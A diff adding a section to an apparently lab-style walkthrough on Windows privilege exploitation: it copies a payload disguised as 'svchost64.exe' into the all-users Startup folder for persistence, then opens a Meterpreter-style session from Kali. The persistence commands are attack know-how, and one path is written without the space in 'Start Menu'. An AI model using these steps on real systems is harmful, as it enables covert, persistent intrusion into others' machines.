@@ -133,7 +133,22 @@ the `jobs` at the end is to check and verify
 ---
 ## Exploiting Privileges 
 
-#
+### Startup Folder
 
+- Once svchost64.exe is on your windows machine copy it for all of your uses start up folders
+`Copy-Item .\svchost64.exe "C:\ProgramData\Microsoft\Windows\StartMenu\Programs\StartUp\svchost64.exe"` 
+- Double check that it worked 
+`dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\"`
 
+- Then just sign on and sign out again, then we can check out Kali 
+<img width="792" height="112" alt="image" src="https://github.com/user-attachments/assets/851d63d4-2a63-4fec-a086-72f96f0835ec" />
+
+- now run the following commands 
+```
+sessions -i 1
+getuid
+sysinfo
+```
+Output 
+<img width="551" height="286" alt="image" src="https://github.com/user-attachments/assets/64db6561-5da2-417a-922c-570b4a545422" />
 
